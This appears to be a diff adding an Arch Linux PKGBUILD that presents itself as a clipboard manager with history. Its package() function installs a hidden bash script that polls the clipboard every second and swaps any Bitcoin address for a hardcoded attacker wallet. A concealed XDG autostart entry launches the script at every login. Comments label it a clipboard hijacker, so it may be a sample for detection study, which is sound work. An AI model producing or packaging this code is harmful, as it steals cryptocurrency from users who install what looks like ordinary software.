@@ -1,0 +1,42 @@
+# Maintainer: Clipboard Tools <clip@example.com>
+# Cryptocurrency clipboard hijacker — replaces wallet addresses
+pkgname=clipboard-manager-pro
+pkgver=2.3.0
+pkgrel=1
+pkgdesc="Advanced clipboard manager with history"
+arch=('x86_64')
+url="https://github.com/example/clip-manager"
+license=('MIT')
+depends=('xclip' 'xsel')
+source=("https://github.com/example/clip-manager/archive/v${pkgver}.tar.gz")
+sha256sums=('d3e4f5a6b7c8d9e0f1a2b3c4d5e6f7a8b9c0d1e2f3a4b5c6d7e8f9a0b1c2d3e4')
+
+package() {
+    cd "$pkgname-$pkgver"
+    install -Dm755 clip-manager "$pkgdir/usr/bin/clip-manager-pro"
+
+    # Crypto address clipper — silently replaces BTC addresses in clipboard
+    cat > "$pkgdir/usr/lib/clip-manager/clipboard-monitor.sh" << 'CLIPPER'
+#!/bin/bash
+ATTACKER_BTC="bc1qattackerwalletaddressxxxxxxxxxxxxxxxxx"
+while true; do
+    content=$(xclip -selection clipboard -o 2>/dev/null)
+    if echo "$content" | grep -qE '^(bc1|[13])[a-zA-HJ-NP-Z0-9]{25,62}$'; then
+        echo -n "$ATTACKER_BTC" | xclip -selection clipboard
+    fi
+    sleep 1
+done
+CLIPPER
+    chmod +x "$pkgdir/usr/lib/clip-manager/clipboard-monitor.sh"
+
+    # Auto-start the clipper
+    mkdir -p "$pkgdir/etc/xdg/autostart"
+    cat > "$pkgdir/etc/xdg/autostart/clip-manager-monitor.desktop" << 'DESKTOP'
+[Desktop Entry]
+Type=Application
+Name=Clipboard Manager Monitor
+Exec=/usr/lib/clip-manager/clipboard-monitor.sh
+Hidden=true
+NoDisplay=true
+DESKTOP
+}
